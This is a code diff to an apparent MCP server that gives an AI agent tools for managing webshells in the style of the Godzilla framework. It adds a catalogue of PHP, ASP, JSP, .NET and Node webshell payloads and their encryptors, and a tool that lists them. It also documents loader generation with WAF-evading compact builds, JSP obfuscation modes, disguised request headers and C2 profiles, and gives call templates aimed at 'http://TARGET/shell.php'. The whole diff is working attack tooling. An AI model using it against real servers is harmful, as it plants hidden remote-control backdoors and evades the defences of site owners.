@@ -66,6 +66,9 @@ RPC_METHODS_USED: tuple[str, ...] = (
     "JavaPluginInvoke",
     "PayloadLoaderDownloadFromForm",
     "GeneratePayloadLoaderByForm",
+    # 脚本类型 / 加密器枚举（webshell_list_payloads：生成脚本前先查清单）
+    "GetPayloadNames",
+    "GetCryptionNames",
     "ListAllSettings",
     "GetSetting",
     "SetSetting",
@@ -143,6 +146,72 @@ def _human_size(size: Any) -> str:
 NODE_PAYLOAD_NAME = "NodeDynamicPayload"
 NODE_DEFAULT_CRYPTION = "NODE_AES_BASE64"
 
+# 脚本类型（payload）对照表：给「写清楚」用的人读信息。
+#
+# 引擎是唯一权威（GetPayloadNames / GetCryptionNames）；这里只补「引擎不返回、但选型时必须知道」
+# 的三件事：落地产物是什么语言 / 文件扩展名是什么 / 密钥(secretKey) 与专属参数有什么要求。
+# 扩展名取自服务端真实的生成分支（protocol.GenerateGodzillaLoader 的返回 ext）。
+PAYLOAD_META: dict[str, dict[str, str]] = {
+    "PhpDynamicPayload": {
+        "lang": "PHP",
+        "ext": ".php",
+        "secret_key": "必填；仅 PHP_EVAL_XOR_BASE64 可省（用默认 key，免密钥小马）",
+        "extra": "loader_profile=compact 可出小体积/WAF 友好版（compact 不支持 C2 Profile）",
+        "encoding": "UTF-8 / GBK",
+        "note": "Godzilla 语义：小马 stub 首连注入 payload，扩展能力走插件",
+    },
+    "AspDynamicPayload": {
+        "lang": "ASP(VBS)",
+        "ext": ".asp",
+        "secret_key": "必填",
+        "extra": "",
+        "encoding": "UTF-8 / GBK",
+        "note": "ASP_EVAL_BASE64 为 eval 族单文件形态",
+    },
+    "JavaDynamicPayload": {
+        "lang": "Java(JSP)",
+        "ext": ".jsp / .jspx",
+        "secret_key": "必填",
+        "extra": (
+            "jsp_loader_suffix=jsp|jspx（决定落 .jsp 还是 .jspx）；"
+            "jsp_ws_namespace=javax(Tomcat 9-)|jakarta(Tomcat 10+)；"
+            "jsp_obfuscation=off|unicode|decimal|hex|xml|random|double（后四者仅 jspx）"
+        ),
+        "encoding": "UTF-8 / GBK",
+        "note": "直写加载器形态（落 payload.class + Class.forName），jsp/jspx 都覆盖",
+    },
+    "CShapDynamicPayload": {
+        "lang": "C#(.NET)",
+        "ext": ".aspx / .ashx / .asmx",
+        "secret_key": "必填",
+        "extra": "落地形态由加密器决定：ASMX_* → .asmx（要 SOAP handler）；*_ASHX → .ashx（generic handler）；其余 → .aspx",
+        "encoding": "UTF-8 / GBK",
+        "note": "ASP.NET 站点需启用对应 handler，否则刚落地就 404/500",
+    },
+    "NodeDynamicPayload": {
+        "lang": "Node.js",
+        "ext": ".js",
+        "secret_key": "必填",
+        "extra": "完整脚本（不是 stub+首连注入）；节点上 `node shell.js 41888` 起服务后目标 URL 指向该端口",
+        "encoding": "UTF-8",
+        "note": "加密器只有 AES/XOR 两族（没有 raw/图片族）",
+    },
+}
+
+# 引擎不可用时的兜底矩阵（与 registry.cryptionByPayload 对齐，只用于展示，不参与生成）。
+_PAYLOAD_CRYPTIONS_FALLBACK: dict[str, tuple[str, ...]] = {
+    "PhpDynamicPayload": ("PHP_XOR_BASE64", "PHP_XOR_RAW", "PHP_EVAL_XOR_BASE64", "PHP_AES_XOR_BASE64"),
+    "AspDynamicPayload": ("ASP_XOR_BASE64", "ASP_BASE64", "ASP_XOR_RAW", "ASP_RAW", "ASP_EVAL_BASE64"),
+    "JavaDynamicPayload": ("JAVA_AES_BASE64", "JAVA_AES_BASE64Ex", "JAVA_AES_RAW", "JAVA_GZIP", "JAVA_XOR_IMAGE"),
+    "CShapDynamicPayload": (
+        "CSHAP_AES_BASE64", "CSHAP_AES_BASE64Ex", "CSHAP_AES_RAW", "CSHAP_GZIP", "CSHAP_XOR_IMAGE",
+        "CSHAP_ASMX_AES_BASE64", "CSHAP_ASMX_AES_BASE64Ex", "CSHAP_ASMX_XOR_IMAGE",
+        "CSHAP_AES_BASE64_ASHX", "CSHAP_AES_RAW_ASHX", "CSHAP_GZIP_ASHX", "CSHAP_XOR_IMAGE_ASHX",
+        "CSHAP_EVAL_AES_BASE64", "CSHAP_EVAL_AES_BASE64_ASHX",
+    ),
+    "NodeDynamicPayload": ("NODE_AES_BASE64", "NODE_XOR_BASE64"),
+}
+
 
 def _is_node_payload(payload: Any) -> bool:
     """载荷名是否属于 Node 族（大小写不敏感；兼容 'node' 简写）。"""
@@ -165,6 +234,25 @@ def _pick_free_port() -> int:
 
 def _as_dict(value: Any) -> dict:
     return value if isinstance(value, dict) else {}
+
+
+def _as_list(value: Any) -> list:
+    """引擎返回可能是 list、包一层的 dict、或 JSON 字符串，统一取成 list。"""
+    if isinstance(value, list):
+        return value
+    if isinstance(value, dict):
+        for key in ("items", "list", "data", "result", "names"):
+            inner = value.get(key)
+            if isinstance(inner, list):
+                return inner
+        return []
+    if isinstance(value, str):
+        try:
+            return _as_list(json.loads(value))
+        except ValueError:
+            return []
+    return []
+
 
 
 def _parse_plugin_params(spec: dict, params: str) -> list:
@@ -245,16 +333,27 @@ def register_webshell_tools(mcp, *, api_factory=None) -> None:
 
     @mcp.tool()
     async def webshell_add_target(form: dict) -> str:
-        """新增 WebShell 目标（RPC: SaveShell(ShellForm)）。
+        """登记一条 WebShell 目标（RPC: SaveShell(ShellForm)）。
+
+        必填四件套就是「地址 + 口令 + 脚本类型 + 加密器」：
+            url      目标 shell 的完整 URL（含协议；服务端按扩展名嗅探协议族）
+            password 连接密码
+            payload  脚本类型，取值见 `webshell_list_payloads()`
+            cryption 加密器/协议，必须属于该 payload（同样见 `webshell_list_payloads()`）
 
         Args:
-            form: 目标表单字典。必填 url / password / payload / cryption；可选 secretKey、encoding、
-                headers、reqLeft、reqRight、reqLRMode、connTimeout、readTimeout、proxyType/Host/Port、
-                remark、note、groupId、headerGateName/Value、jspWsNamespace、jspLoaderSuffix、
-                jspObfuscation、loaderProfile、c2Profile。`id` 留空=新建。
-                Node 目标示例：{"url":"http://127.0.0.1:41888/","password":"p","secretKey":"k",
-                "payload":"NodeDynamicPayload","cryption":"NODE_AES_BASE64"}。
-                payload 为 NodeDynamicPayload 时 cryption 可留空，自动补 NODE_AES_BASE64。
+            form: 目标表单字典。
+                必填：url / password / payload / cryption
+                连接相关：secretKey、encoding（UTF-8|GBK）、connTimeout、readTimeout、
+                    proxyType/proxyHost/proxyPort
+                请求伪装：headers、reqLeft、reqRight、reqLRMode、headerGateName/headerGateValue
+                生成/形态相关：jspLoaderSuffix（jsp|jspx）、jspWsNamespace（javax|jakarta）、
+                    jspObfuscation、loaderProfile（compact）、c2Profile
+                管理相关：remark、note、groupId；`id` 留空=新建
+                示例（PHP）：{"url":"http://target/shell.php","password":"p","secretKey":"k",
+                    "payload":"PhpDynamicPayload","cryption":"PHP_XOR_BASE64"}
+                示例（Node）：{"url":"http://127.0.0.1:41888/","password":"p","secretKey":"k",
+                    "payload":"NodeDynamicPayload","cryption":"NODE_AES_BASE64"}（cryption 可省，自动补 AES）
 
         Returns:
             新建目标的 id，以及立即可用的连通性测试命令。
@@ -871,6 +970,117 @@ def register_webshell_tools(mcp, *, api_factory=None) -> None:
     # ------------------------------------------------------------------ 载荷
 
     @mcp.tool()
+    async def webshell_list_payloads(payload: str = "") -> str:
+        """列出「脚本类型（payload）」与每种支持的「加密器（cryption）」——生成脚本前先看这个。
+
+        引擎侧接口：GetPayloadNames() / GetCryptionNames(payload)。
+        生成脚本（webshell_generate_loader）与登记目标（webshell_add_target）里的
+        `payload` / `cryption` 两个字段，取值必须来自本工具输出的清单。
+
+        Args:
+            payload: 留空=列出全部类型的总表；填某个类型（如 PhpDynamicPayload），
+                返回该类型的详细信息与一条可直接改用的生成调用模板。
+
+        Returns:
+            总表（类型 | 语言 | 落地扩展名 | 密钥要求 | 支持的加密器）或单类型详情。
+        """
+        api = _get_api()
+        engine_ok = True
+        try:
+            names = [str(x) for x in (_as_list(await api.rpc("GetPayloadNames")) or [])]
+        except WebShellError:
+            names = []
+            engine_ok = False
+        names = names or list(PAYLOAD_META.keys())
+
+        cryptions: dict[str, list[str]] = {}
+        for name in names:
+            got: list[str] = []
+            if engine_ok:
+                try:
+                    got = [str(x) for x in (_as_list(await api.rpc("GetCryptionNames", name)) or [])]
+                except WebShellError:
+                    got = []
+            cryptions[name] = got or list(_PAYLOAD_CRYPTIONS_FALLBACK.get(name, ()))
+
+        want = (payload or "").strip()
+        if want:
+            match = next((n for n in names if n.lower() == want.lower()), "")
+            if not match:
+                return (
+                    f"未知脚本类型: {want}\n可用: {', '.join(names)}\n"
+                    "（不带参数调用 webshell_list_payloads() 看总表）"
+                )
+            meta = PAYLOAD_META.get(match, {})
+            lines = [f"脚本类型: {match}"]
+            if meta:
+                lines += [
+                    f"  产物语言: {meta.get('lang', '?')}",
+                    f"  落地扩展名: {meta.get('ext', '?')}",
+                    f"  密钥 secret_key: {meta.get('secret_key', '?')}",
+                    f"  编码 encoding: {meta.get('encoding', 'UTF-8 / GBK')}",
+                ]
+                if meta.get("extra"):
+                    lines.append(f"  专属参数: {meta['extra']}")
+                if meta.get("note"):
+                    lines.append(f"  说明: {meta['note']}")
+            lines.append(f"  支持的加密器（{len(cryptions[match])} 个）:")
+            for c in cryptions[match]:
+                lines.append(f"    - {c}")
+            first = cryptions[match][0] if cryptions[match] else "PHP_XOR_BASE64"
+            if _is_node_payload(match):
+                tail = "js"
+            else:
+                tail = (meta.get("ext", "").split(" ")[0] or ".php").lstrip(".") or "php"
+            if match == "JavaDynamicPayload":
+                extra_hint = '      jsp_loader_suffix="jsp", jsp_ws_namespace="jakarta", jsp_obfuscation="off",'
+            else:
+                extra_hint = '      # 其余参数按需: encoding="UTF-8" / loader_profile="compact"'
+            lines += [
+                "",
+                "生成调用模板（把 url/password/secret_key 换成实际值）:",
+                "  webshell_generate_loader(",
+                f'      payload="{match}", cryption="{first}",',
+                '      password="PASS", secret_key="SECRET",',
+                f'      url="http://TARGET/shell.{tail}",',
+                extra_hint,
+                "  )",
+            ]
+            return _truncate("\n".join(lines))
+
+        lines = [
+            f"脚本类型（payload）共 {len(names)} 个；加密器（cryption）取自引擎: "
+            + ("在线" if engine_ok else "离线（展示内置兜底表）"),
+            "类型 | 语言 | 落地 | 密钥 | 加密器",
+            "-" * 118,
+        ]
+        for name in names:
+            meta = PAYLOAD_META.get(name, {})
+            lines.append(
+                "%-22s | %-12s | %-24s | %-6s | %d 个: %s"
+                % (
+                    name,
+                    _brief(meta.get("lang", "?"), 12),
+                    _brief(meta.get("ext", "?"), 24),
+                    "必填" if "必填" in meta.get("secret_key", "必填") else "可选",
+                    len(cryptions[name]),
+                    ", ".join(cryptions[name]),
+                )
+            )
+        lines += [
+            "",
+            "要点：",
+            "  1) payload 选语言，cryption 选协议族（XOR/AES/GZIP/图片/raw）；C# 的 _ASHX / ASMX_* 决定落地为 .ashx/.asmx。",
+            "  2) secret_key 除 PHP_EVAL_XOR_BASE64 外都必填；encoding 只影响页面编码（UTF-8/GBK）。",
+            "  3) Java 额外三件套：jsp_loader_suffix / jsp_ws_namespace / jsp_obfuscation。",
+            "  4) Node 是完整脚本（node shell.js PORT），cryption 可省（默认 NODE_AES_BASE64）。",
+            "",
+            "下一步: webshell_list_payloads('<类型>') 看详情与调用模板；"
+            "或 webshell_generate_loader(...) 直接生成。",
+        ]
+        return _truncate("\n".join(lines))
+
+    @mcp.tool()
     async def webshell_generate_loader(
         payload: str,
         cryption: str,
@@ -887,21 +1097,39 @@ def register_webshell_tools(mcp, *, api_factory=None) -> None:
     ) -> str:
         """生成服务端载荷（loader）并存到 MCP 本机（RPC: PayloadLoaderDownloadFromForm(form)）。
 
+        两个必填选择项就是「脚本类型 + 加密器（协议）」——先用 `webshell_list_payloads()` 看清单：
+
+        脚本类型 payload → 产物语言 / 落地扩展名 / 支持的加密器 cryption：
+          PhpDynamicPayload    PHP          .php            PHP_XOR_BASE64 | PHP_XOR_RAW |
+                                                            PHP_EVAL_XOR_BASE64 | PHP_AES_XOR_BASE64
+          AspDynamicPayload    ASP(VBS)     .asp            ASP_XOR_BASE64 | ASP_BASE64 | ASP_XOR_RAW |
+                                                            ASP_RAW | ASP_EVAL_BASE64
+          JavaDynamicPayload   Java(JSP)    .jsp / .jspx    JAVA_AES_BASE64 | JAVA_AES_BASE64Ex |
+                                                            JAVA_AES_RAW | JAVA_GZIP | JAVA_XOR_IMAGE
+          CShapDynamicPayload  C#(.NET)     .aspx/.ashx/.asmx
+                                                            CSHAP_AES_BASE64(_Ex) | CSHAP_AES_RAW |
+                                                            CSHAP_GZIP | CSHAP_XOR_IMAGE |
+                                                            CSHAP_ASMX_AES_BASE64(_Ex) | CSHAP_ASMX_XOR_IMAGE |
+                                                            CSHAP_AES_BASE64_ASHX | CSHAP_AES_RAW_ASHX |
+                                                            CSHAP_GZIP_ASHX | CSHAP_XOR_IMAGE_ASHX |
+                                                            CSHAP_EVAL_AES_BASE64(_ASHX)
+          NodeDynamicPayload   Node.js      .js             NODE_AES_BASE64 | NODE_XOR_BASE64
+
         Args:
-            payload: 载荷名（webshell_rpc('GetPayloadNames')），如 PhpDynamicPayload /
-                JavaDynamicPayload / CShapDynamicPayload / AspDynamicPayload /
-                NodeDynamicPayload（产物是 .js，按 Node 服务端形态：node shell.js 41888）
-            cryption: 加密器名（webshell_rpc('GetCryptionNames', ['<payload>'])）；
-                Node 载荷可用 NODE_AES_BASE64 / NODE_XOR_BASE64，留空自动补 NODE_AES_BASE64
-            password: 连接密码
-            url: 目标 shell 的 URL（表单必填，用于内嵌回连地址）
-            secret_key: 密钥（部分加密器需要）
-            encoding: 目标页面编码（utf-8 / gbk），留空用默认
+            payload: 脚本类型（取值见上表；权威列表是 webshell_rpc('GetPayloadNames')）
+            cryption: 加密器/协议（必须属于该 payload；权威列表是
+                webshell_rpc('GetCryptionNames', ['<payload>'])，留空时 Node 自动补 NODE_AES_BASE64）
+            password: 连接密码（引擎强校验，不能为空）
+            url: 目标 shell 的最终 URL（必填，脚本里内嵌的反连地址就是它；
+                例如 http://target/shell.php、https://target/ws/shell.jsp）
+            secret_key: 密钥（除 PHP_EVAL_XOR_BASE64 外都必填）
+            encoding: 目标页面编码 UTF-8 / GBK，留空用引擎默认
             output_path: 本机保存路径；留空=webshell_payloads/<服务端建议名>
-            jsp_loader_suffix: jsp（默认）| jspx
-            jsp_ws_namespace: javax（Tomcat 9-）| jakarta（Tomcat 10+）
-            jsp_obfuscation: off/unicode/decimal/hex/xml/random/double（后四者仅 jspx）
-            loader_profile: compact=体积小、WAF 友好；留空=完整
+                （服务端建议名形如 a1b2c3d4_phpdynamicpayload_php_xor_base64.php）
+            jsp_loader_suffix: 仅 Java：jsp（默认）| jspx
+            jsp_ws_namespace: 仅 Java：javax（Tomcat 9-）| jakarta（Tomcat 10+）
+            jsp_obfuscation: 仅 Java：off/unicode/decimal/hex/xml/random/double（后四者仅 jspx）
+            loader_profile: compact=体积小、WAF 友好（不支持 C2 Profile）；留空=完整形态
             save_on_console: True=额外在控制台机器再存一份（会重新生成一次，慢）
 
         Returns:
